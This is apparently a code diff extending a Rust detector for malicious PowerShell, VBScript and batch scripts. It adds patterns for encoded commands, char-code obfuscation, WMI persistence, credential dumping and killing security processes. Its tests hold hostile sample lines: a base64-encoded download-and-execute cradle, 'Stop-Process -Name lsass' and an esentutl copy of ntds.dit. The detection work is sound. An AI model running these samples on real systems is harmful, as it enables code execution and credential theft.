@@ -329,15 +329,55 @@ fn base64_arguments(text: &str, anchor: &str) -> Vec<String> {
             break;
         }
         let window = window_after(text, m.end(), 4096);
-        let Some(found) = RE_B64_ARG.find(window) else {
+        if let Some(found) = RE_B64_ARG.find(window) {
+            let payload = payload_text(found.as_str());
+            if !payload.is_empty() && !payloads.contains(&payload) {
+                payloads.push(payload);
+            }
+            continue;
+        }
+        // 兼容 `$b = '...'; [Convert]::FromBase64String($b)` 写法：实参是
+        // 变量时回溯变量赋值的 Base64 字面量，避免只解码直接字面量漏检。
+        let Some(var_name) = base64_variable_reference(window) else {
             continue;
         };
-        let payload = payload_text(found.as_str());
-        if !payload.is_empty() && !payloads.contains(&payload) {
-            payloads.push(payload);
+        for blob in variable_base64_assignments(text, &var_name) {
+            if payloads.len() >= 2 {
+                break;
+            }
+            let payload = payload_text(&blob);
+            if !payload.is_empty() && !payloads.contains(&payload) {
+                payloads.push(payload);
+            }
         }
     }
     payloads
+}
+
+re_static!(
+    RE_B64_VAR_REF,
+    r#"(?i)^\s*\(?\s*["']?\$?([a-z_][a-z0-9_]{1,40})\b"#
+);
+
+fn base64_variable_reference(window: &str) -> Option<String> {
+    RE_B64_VAR_REF
+        .captures(window)
+        .and_then(|caps| caps.get(1))
+        .map(|m| m.as_str().to_string())
+}
+
+fn variable_base64_assignments(text: &str, var_name: &str) -> Vec<String> {
+    let pattern = format!(
+        r#"(?i)(?:^|[\s;])(?:set\s+|dim\s+)?\$?{}\s*=\s*["']?([A-Za-z0-9+/=]{{40,}})"#,
+        regex::escape(var_name)
+    );
+    let Ok(re) = Regex::new(&pattern) else {
+        return Vec::new();
+    };
+    re.captures_iter(text)
+        .take(2)
+        .filter_map(|caps| caps.get(1).map(|m| m.as_str().to_string()))
+        .collect()
 }
 
 // ---------------------------------------------------------------------------
@@ -444,6 +484,16 @@ fn is_vb_trivial(arg: &str) -> bool {
     )
 }
 
+fn is_trivial_char_code(arg: &str) -> bool {
+    let lower = arg.to_ascii_lowercase();
+    let code = if let Some(hex) = lower.strip_prefix("0x") {
+        u32::from_str_radix(hex, 16).ok()
+    } else {
+        lower.parse::<u32>().ok()
+    };
+    matches!(code, Some(9 | 10 | 13 | 32 | 34 | 39))
+}
+
 fn nontrivial_chr_count(text: &str) -> usize {
     let mut count = 0usize;
     for caps in RE_CHR_CALL.captures_iter(text) {
@@ -460,6 +510,13 @@ fn nontrivial_chr_count(text: &str) -> usize {
             continue;
         }
         count += 1;
+    }
+    for caps in RE_PS_CHAR_CAST.captures_iter(text) {
+        if let Some(arg) = caps.get(1) {
+            if !is_trivial_char_code(arg.as_str()) {
+                count += 1;
+            }
+        }
     }
     count
 }
@@ -524,7 +581,11 @@ re_static!(
 );
 re_static!(
     RE_PS_DOWNLOAD_ALIASES,
-    r"(?:^|[\s;|&(])(?:iwr|irm)(?:[\s;|&)]|$)"
+    r"(?:^|[\s;|&(])(?:iwr|irm)(?:[\s;|&)(]|$)"
+);
+re_static!(
+    RE_PS_DOWNLOAD_SHELL_ALIASES,
+    r"(?:^|[\s;|&(])(?:curl|wget)(?:[\s;|&)]|$)"
 );
 re_static!(
     RE_ASSEMBLY_LOAD,
@@ -553,7 +614,7 @@ re_static!(
 );
 re_static!(
     RE_MP_STRONG,
-    r"-mapsreporting\s+disabled\b|-submitsamplesconsent\s+neversend\b"
+    r#"-mapsreporting\s+["']?(?:disabled|0)\b|-submitsamplesconsent\s+["']?(?:neversend|2)\b|-puaprotection\s+["']?(?:disabled|0)\b"#
 );
 re_static!(RE_MP_FALSE_TAIL, r#"^[\s:=]*["']?\$?(?:false|0)\b"#);
 re_static!(RE_MARSHAL_MEMORY, r"virtualalloc|allochglobal|writeprocessmemory|ntallocatevirtualmemory");
@@ -566,9 +627,15 @@ re_static!(RE_MARSHAL_PTR, r"ptrtostring(?:bstr|ansi|auto)?|securestringtobstr")
 const PS_ENCODED_SWITCH: &str = r"(?:-encodedcommand|-encodedcomman|-encodedcomma|-encodedcomm|-encodedcom|-encodedco|-encodedc|-encoded|-encode|-encod|-enco|-enc|-en|-ec|-e)";
 static RE_ENCODED_CMD: LazyLock<Regex> = LazyLock::new(|| {
     Regex::new(&format!(
-        r#"(?i)(?:^|\s){PS_ENCODED_SWITCH}\b\s+["']?([A-Za-z0-9+/=]{{40,}})"#
+        r#"(?i)(?:^|\s){PS_ENCODED_SWITCH}\b[\s:]+["']?([A-Za-z0-9+/=]{{40,}})"#
     ))
     .expect("encoded command regex")
+});
+static RE_ENCODED_VAR: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(&format!(
+        r#"(?i)(?:^|\s){PS_ENCODED_SWITCH}\b[\s:]+["']?\$([A-Za-z_][A-Za-z0-9_]{{0,40}})"#
+    ))
+    .expect("encoded var regex")
 });
 static RE_ENCODED_SWITCH: LazyLock<Regex> = LazyLock::new(|| {
     Regex::new(&format!(r"(?i)(?:^|\s){PS_ENCODED_SWITCH}\b")).expect("encoded switch regex")
@@ -737,7 +804,7 @@ re_static!(
     RE_NETSH_FIREWALL,
     r"\bnetsh\s+(?:advfirewall\s+set\s+[^\n]{0,80}\bstate\s+off\b|(?:advfirewall\s+)?firewall\s+set\s+[^\n]{0,120}\b(?:off|disable)\b)"
 );
-re_static!(RE_NETFW_FALSE, r#"-enabled\s+["']?false"#);
+re_static!(RE_NETFW_FALSE, r#"-enabled[\s:]+["']?\$?false\b"#);
 re_static!(
     RE_POLICY_SABOTAGE,
     r"disabletaskmgr|disableregistrytools|disablecmd|nofolderoptions|hidefileext|norun\b|nodriveautorun"
@@ -838,7 +905,7 @@ re_static!(RE_VBS_RUN, r"\.\s*(?:run|exec)\b");
 re_static!(RE_VBS_IE, r"internetexplorer\.application|shell\.application");
 re_static!(
     RE_VBS_IE_ACTION,
-    r"\.navigate\s*\(|\.document\.(?:documentelement|body|write)|\.run\s*\("
+    r"\.navigate\s*\(|\.document\.(?:documentelement|body|write)|\.run\s*\(|\.shellexecute\b"
 );
 re_static!(RE_SHELL_DOWNLOAD_TOOL, r"\b(?:wget|curl)\b");
 re_static!(
@@ -911,6 +978,22 @@ re_static!(
 re_static!(
     RE_CRED_MIMIKATZ,
     r"\b(?:mimikatz|sekurlsa|invoke-mimikatz)\b"
+);
+re_static!(
+    RE_CRED_ESENTUTL,
+    r"\besentutl(?:\.exe)?\b[^\n]{0,160}\bntds\.dit\b"
+);
+re_static!(
+    RE_STOP_CRITICAL,
+    r#"\bstop-process\b[^\n]{0,100}(?:-name\s+)?["']?(winlogon|lsass|csrss|smss|wininit)\b"#
+);
+re_static!(
+    RE_PS_CHAR_CAST,
+    r"(?i)\[\s*char\s*\]\s*(0x[0-9a-f]{1,4}|\d{1,5})\b"
+);
+re_static!(
+    RE_WMI_PERSIST_ACTION,
+    r"\bspawninstance_?|\bput_|set-wmiinstance|set-ciminstance|new-ciminstance|register-cimindicationevent|invoke-cimmethod|\bmofcomp(?:\.exe)?\b|\bwmic(?:\.exe)?\b[^\n]{0,200}\bcreate\b"
 );
 
 const AV_SERVICES: &str = "windefend|windows defender|sense|securityhealthservice|wdnissvc|wuauserv|sharedaccess|mpssvc|mcafee|mcshield|avast|avastsvc|avgsvc|avp|kaspersky|ekrn|eset|nod32|symantec|ccsvchst|avguard|360rp|360sd|360safe|360tray|zhudongfangyu|qqpcmgr";
@@ -1093,6 +1176,7 @@ fn collect_credentials(ctx: &Ctx) -> Vec<Hit> {
         || low.contains("mimikatz")
         || low.contains("sekurlsa")
         || low.contains("ntdsutil")
+        || low.contains("esentutl")
         || (low.contains("reg") && low.contains("save")))
     {
         return Vec::new();
@@ -1102,6 +1186,7 @@ fn collect_credentials(ctx: &Ctx) -> Vec<Hit> {
         || RE_CRED_REG_SAVE.is_match(low)
         || RE_CRED_NTDSUTIL.is_match(low)
         || RE_CRED_MIMIKATZ.is_match(low)
+        || RE_CRED_ESENTUTL.is_match(low)
     {
         return vec![hit("credential_dump")];
     }
@@ -1116,7 +1201,9 @@ fn collect_powershell(ctx: &mut Ctx) -> Vec<Hit> {
     } else {
         None
     };
-    let has_download = RE_PS_DOWNLOAD_TOKENS.is_match(low) || RE_PS_DOWNLOAD_ALIASES.is_match(low);
+    let has_download = RE_PS_DOWNLOAD_TOKENS.is_match(low)
+        || RE_PS_DOWNLOAD_ALIASES.is_match(low)
+        || (ctx.kind == "ps1" && RE_PS_DOWNLOAD_SHELL_ALIASES.is_match(low));
     if has_download && url.is_some() {
         hits.push(hit_detail(
             "ps_download",
@@ -1214,6 +1301,29 @@ fn collect_powershell(ctx: &mut Ctx) -> Vec<Hit> {
                 break;
             }
         }
+        if seen < 4 {
+            for caps in RE_ENCODED_VAR.captures_iter(&merged) {
+                let Some(var) = caps.get(1) else {
+                    continue;
+                };
+                for blob in variable_base64_assignments(&merged, var.as_str()) {
+                    if seen == 0 {
+                        hits.push(hit_detail(
+                            "ps_encoded_command",
+                            format!("变量 ${}", var.as_str()),
+                        ));
+                    }
+                    queue_decoded(&mut ctx.decoded_texts, payload_text(&blob));
+                    seen += 1;
+                    if seen >= 4 {
+                        break;
+                    }
+                }
+                if seen >= 4 {
+                    break;
+                }
+            }
+        }
     }
     hits
 }
@@ -1309,6 +1419,17 @@ fn collect_downloaders(ctx: &Ctx) -> Vec<Hit> {
     hits
 }
 
+fn wmi_event_persistence(low: &str) -> bool {
+    if low.contains("register-wmievent") {
+        return true;
+    }
+    let has_class = low.contains("__eventfilter")
+        || low.contains("commandlineeventconsumer")
+        || low.contains("activescripteventconsumer")
+        || low.contains("__filtertoconsumerbinding");
+    has_class && RE_WMI_PERSIST_ACTION.is_match(low)
+}
+
 fn collect_persistence(ctx: &Ctx) -> Vec<Hit> {
     let mut hits = Vec::new();
     let low = ctx.compact.as_str();
@@ -1344,12 +1465,7 @@ fn collect_persistence(ctx: &Ctx) -> Vec<Hit> {
     {
         hits.push(hit("persist_service_create"));
     }
-    if low.contains("register-wmievent")
-        || low.contains("__eventfilter")
-        || low.contains("commandlineeventconsumer")
-        || low.contains("activescripteventconsumer")
-        || low.contains("__filtertoconsumerbinding")
-    {
+    if wmi_event_persistence(low) {
         hits.push(hit("persist_wmi_event"));
     }
     hits
@@ -1502,6 +1618,15 @@ fn collect_defense_evasion(ctx: &Ctx) -> Vec<Hit> {
             hits.push(hit_detail(
                 "defense_process_kill_critical",
                 format!("{} 个系统进程", critical.len()),
+            ));
+        }
+    }
+    if low.contains("stop-process") {
+        if let Some(caps) = RE_STOP_CRITICAL.captures(low) {
+            let name = caps.get(1).map(|m| m.as_str()).unwrap_or("");
+            hits.push(hit_detail(
+                "defense_process_kill_critical",
+                format!("Stop-Process {name}"),
             ));
         }
     }
@@ -1728,7 +1853,7 @@ fn collect_obfuscation(ctx: &mut Ctx) -> Vec<Hit> {
     }
 
     let mut chr_count = 0usize;
-    if ctx.rule.contains("chr") {
+    if ctx.rule.contains("chr") || ctx.rule.contains("char") {
         chr_count = nontrivial_chr_count(&ctx.rule);
     }
     if chr_count >= 20 {
@@ -2088,5 +2213,60 @@ mod tests {
             .contains(&"obf_eval_decode".to_string()));
         assert!(!ids("<html><script>var x = atob(\"aGVsbG8=\");</script></html>", "hta")
             .contains(&"obf_eval_decode".to_string()));
+    }
+
+    #[test]
+    fn resolves_base64_and_encoded_command_variables_and_colon_switch() {
+        let payload = "IEX (New-Object Net.WebClient).DownloadString('http://x.invalid/a')";
+        let mut bytes = Vec::new();
+        for unit in payload.encode_utf16() {
+            bytes.extend_from_slice(&unit.to_le_bytes());
+        }
+        let b64 = B64.encode(bytes);
+        let from_b64 = format!("$B64Data = '{b64}'\n[Convert]::FromBase64String($B64Data)\n");
+        let found = ids(&from_b64, "ps1");
+        assert!(found.contains(&"ps_frombase64".to_string()));
+        assert!(found.contains(&"ps_iex".to_string()));
+        assert!(found.contains(&"ps_download".to_string()));
+        let encoded = format!("$EncCmd = '{b64}'\npowershell.exe -NoProfile -enc $EncCmd\n");
+        let found = ids(&encoded, "ps1");
+        assert!(found.contains(&"ps_encoded_command".to_string()));
+        assert!(found.contains(&"ps_iex".to_string()));
+        assert!(found.contains(&"ps_download".to_string()));
+        let colon = format!("powershell.exe -NoProfile -EncodedCommand:{b64}\n");
+        let found = ids(&colon, "ps1");
+        assert!(found.contains(&"ps_encoded_command".to_string()));
+        assert!(found.contains(&"ps_iex".to_string()));
+    }
+
+    #[test]
+    fn detects_char_cast_build_and_ignores_trivial_chars() {
+        let codes = [
+            73, 69, 88, 40, 78, 101, 119, 45, 79, 98, 106, 101, 99, 116, 41, 46, 68, 111, 119,
+            110, 108, 111, 97, 100,
+        ];
+        let expr: Vec<String> = codes.iter().map(|code| format!("[char]{code}")).collect();
+        let script = format!("IEX ({})\n", expr.join(" + "));
+        let found = ids(&script, "ps1");
+        assert!(found.contains(&"obf_chr_build".to_string()));
+        assert!(found.contains(&"obf_dynamic_exec".to_string()));
+        let benign = "[char]10 + [char]13 + [char]32 + [char]34; ".repeat(10);
+        assert!(!ids(&benign, "ps1").contains(&"obf_chr_build".to_string()));
+    }
+
+    #[test]
+    fn wmi_persistence_requires_creation_and_ps_shell_aliases_are_scoped() {
+        let pos = "Set b = GetObject(\"winmgmts:root\\\\subscription:__FilterToConsumerBinding\").SpawnInstance_\nb.Put_\n";
+        assert!(ids(pos, "vbs").contains(&"persist_wmi_event".to_string()));
+        let neg = "Set c = GetObject(\"winmgmts:\").Get(\"ActiveScriptEventConsumer\")\n";
+        assert!(!ids(neg, "vbs").contains(&"persist_wmi_event".to_string()));
+        assert!(ids("curl https://x.invalid/a.ps1 -OutFile a.ps1\n", "ps1")
+            .contains(&"ps_download".to_string()));
+        assert!(!ids("curl http://x.invalid/a -o a.bin\n", "bat")
+            .contains(&"ps_download".to_string()));
+        assert!(ids("Stop-Process -Name lsass -Force\n", "ps1")
+            .contains(&"defense_process_kill_critical".to_string()));
+        assert!(ids("esentutl.exe /y C:\\Windows\\NTDS\\ntds.dit /d C:\\temp\\ntds.dit\n", "bat")
+            .contains(&"credential_dump".to_string()));
     }
 }
